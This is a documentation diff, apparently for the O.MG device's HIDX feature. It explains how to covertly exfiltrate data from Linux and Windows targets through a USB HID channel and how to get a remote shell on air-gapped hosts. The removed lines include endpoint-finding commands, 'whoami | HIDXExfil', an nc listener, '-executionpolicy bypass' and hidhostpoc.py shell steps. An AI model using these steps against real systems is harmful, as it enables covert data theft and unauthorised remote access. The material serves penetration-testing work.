@@ -47,8 +47,8 @@ Exfiltrated data will now be saved onto the OMG devices flash storage and can be
 
 ## Covert-Exfiltration in Action ##
 After you have configured HIDX to your need, exfiltrating data is easy and straight forward:
-- **Linux**: If your target is a Linux host, exfiltrating data is as easy as piping output to the OMG device. Depending on the distro, elevated privileges may be required. After inserting the OMG device, you have to identify the endpoint: ```dmesg|grep hidraw|grep hiddev|grep input2|tail -n1|awk -F ',' '{print $2}'|awk -F ':' '{print $1}'```. Depending on the output, exfiltration is as easy as piping the output to the defined endpoint: ```echo output > /dev/hidraw3```.
-- **Windows**: If your target is a Windows host, exfiltration can be performed by importing the HIDXExfil POC via powershell, which can be downloaded [here](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/powershell). Afterwards you can exfiltrate data by piping output to the function: ```whoami | HIDXExfil```. For more advanced usage, refer to the POCs' description. 
+- **Linux**: For Unix based systems, refer to the instructions on using commands to utilize Covert Exfiltration to exfiltrate data, [`Linux: Covert Exfiltration`](  )
+- **Windows**: For Windows, refer to the instructions on using the PoC script via Powershell, [`Windows: Covert Exfiltration`](https://github.com/O-MG/O.MG-Firmware/wiki/HIDX-Stealth-Link-%E2%80%90-Windows#windows-covert-exfiltration)
 
 
 ## Covert Proxy
@@ -63,103 +63,19 @@ If you want to use the OMG device as a proxy for exfiltrated data, open up [SETT
 
 ![HIDX menu](https://imgur.com/fxaRJqF.png)
 
-Afterwards, data can be received via the listening host. Any language or tool that supports a listening TCP socket can be used with the OMG device. The easiest example is utilizing nc (netcat) to create a persistent listener to receive the relayed data: ```nc -kvl 0.0.0.0 1234```
+Afterwards, data can be received via the listening host. Any language or tool that supports a listening TCP socket can be used with the OMG device. The easiest example is utilizing nc (netcat) to create a persistent listener to receive the relayed data: ```nc -kvl 0.0.0.0 1234```, but you may want to use our listener for the best experience:[`Universal Python listener`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/universal-hidxcli.py)
 
-### Windows ###
-
-A bidirectional, powershell like connection can be achieved using the [`win-hidshell.ps1 PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/powershell/win-hidshell.ps1) in combination with our [`Universal Python listener`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/universal-hidxcli.py).
-
-First of all you need to configure your HIDX settings. Open up [SETTINGS] and navigate to the bottom of the [USB] tab. Configure HIDX with an IP-address and port the OMG device can connect to and start "HIDX TCP" by toggleing the switch. For the best experience, you may want to enable HIDX on boot aswell.
-
-![HIDX menu](https://imgur.com/fxaRJqF.png)
-
-#### Creating the Destination Listener  ####
-
-Any language or tool that supports a listening TCP socket can be used with the OMG Air Gap Comms. Due to certain limitations and for the best experience, our [`Universal Python listener`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/python/universal-hidxcli.py) is highly recommended.
-
-Afterwards you can start the python listener on your receiving host with the port you defined above. This will create a network connection between your host and the OMG Elite device: `python3 universal-hidxcli.py <host> <port>`
+You can start the python listener on your receiving host with the port you defined above. This will create a network connection between your host and the O.MG Elite device: `python3 universal-hidxcli.py <host> <port>`
 
 ![Py listener](https://imgur.com/MAuYxAn.png)
 
 _The message above refers to the O.MG device successfully connecting to the python listener_
 
-#### Identifying the endpoint ####
 
-When plugging in your OMG Device you must identify the HID Endpoint to use. Setting a specific VID/PID can help with this identification. 
+To demonstrate the PoCs power, Covert Proxy was utilized to gain remote access to systems, not requiring them to have a network connection:
 
-After importing the powershell PoC, `import-module .\win-hidshell.ps1`, the OMG device can be defined simply via the `VendorID` and `ProductID` parameters: `HIDXshell -VendorID D3C0 -ProductID D34D`. When not defined, the PoC uses the default values of the OMG device (D3C0&D3C0).
-The system should now be ready to receive commands.
-
-_You may need to allow the execution of scripts via the Execution Policy. The easiest way is to start powershell with the parameter `-executionpolicy bypass`_
-
-![HIDXshell powershell](https://imgur.com/bdykYWh.png)
-
-#### Remote Shell in Action ####
-
-If everything went successful, Powershell commands and syntax can now be used to interact with the system remotely.
-
-![Py execution](https://imgur.com/G6EN61d.png)
-
-_Keep in mind: A network connection is only established between your host and the OMG device, slow connections may be expected. The target system does not need any network connection at all._
-
-### Linux ###
-
-#### Identifying the endpoint ####
-
-After plugging in your OMG Device you must identify the HID Endpoint to use. Setting a specific VID/PID can help with this identification and can be used to automate the process. These instructions demonstrate how to manually identify the device.
-
-On Linux you can run the `dmesg` command to identify which HID Device:
-![HID Device Mapping](https://i.imgur.com/fUlsnck.png)
-OMG Elite devices come with three HID endpoints, the HID endpoint you want to pick the last device listed in the logs. In this example _0003:D3C0:D34d.033_ identifies as raw HID device `hidraw3`. Make sure to identify which device it is as different targets may have existing raw HID devices. 
-
-For these examples, we will be using `/dev/hidraw3`. 
-
-#### Creating the Destination Listener  ####
-
-Any language or tool that supports a listening TCP socket can be used with the OMG Air Gap Comms. The easiest example is utilizing `nc` (netcat) to create a persistent listener to get and send traffic.
-
-First of all you need to configure your HIDX settings. Open up [SETTINGS] and navigate to the bottom of the [USB] tab. Configure HIDX with an IP-address and port the OMG device can connect to and start "HIDX TCP" by toggleing the switch. For the best experience, you may want to enable HIDX on boot aswell.
-
-![HIDX menu](https://imgur.com/fxaRJqF.png)
-
-_Keep in mind: The address and port you defined for HIDX need to be reachable via your OMG device._
-
-On the destination host for a simple listener you can do the following
-
-```bash
-nc -kvl 0.0.0.0 1234
-```
-(Note, `ncat` provides additional features such as showing source IP connection)
-
-More advanced connections can be possible utilizing custom tooling in the language of your choice and you can even design a custom (ascii) protocol for target and destination to communicate over. More advanced examples may be available in the [`tools/HIDX`](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX) folder of the GitHub Firmware Repository.
-
-#### Air Gap Host Comms in Action ####
-
-A proof of concept is provided in the [`tools/HIDX`](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX) folder which provides an example of how to establish a bi-directional connection. Using the example code `hidhostpoc.py` you can create a bi-directional connection allowing full access into a host not connected to the same network as yourself. 
-
-To launch you need python3, no other dependencies are required at this time. Run the following command with the appropriate hid endpoint.  
-
-```bash
-python3 hidhostpoc.py /dev/hidraw3
-```
-When running `hidhostpoc.py` without any endpoint defined, it tries to use the correct one automatically.
-You should see the following a output if successful:
-```
-Ready
-In Listener
-Running...
-```
-From there on your target host:
-[args: keep alive, verbose, listen]
-```bash
-nc -kvl 0.0.0.0 1234`
-Listening on 0.0.0.0 1234
-```
-Wait for the OMG Device to connect you will see:
-```
-Connection received on 0 34132
-```
-Where `34132` is a random ephimeral port. Once the OMG Device is connected you can run commands, you may need to hit enter twice to ensure command is sent. 
+- **Windows**: As an example of the Covert Proxies' capabilities, a bidirectional, powershell like connection was achieved, using the [`win-hidshell.ps1 PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/powershell/win-hidshell.ps1). For instructions on this PoC, visit the instruction-page:[`Windows: Covert Proxy`](https://github.com/O-MG/O.MG-Firmware/wiki/HIDX-Stealth-Link-%E2%80%90-Windows#windows-covert-proxy)
+- **Linux**: For Linux systems, instructions on how to utilize a PoC to gain remote access, can be found here: [`Linux: Covert Proxy`](https://github.com/O-MG/O.MG-Firmware/wiki/HIDX-Stealth-Link:-Linux#linux-covert-proxy)
 
 # C2 #
 Control your O.MG Devices from anywhere. Control a fleet of them if you need!
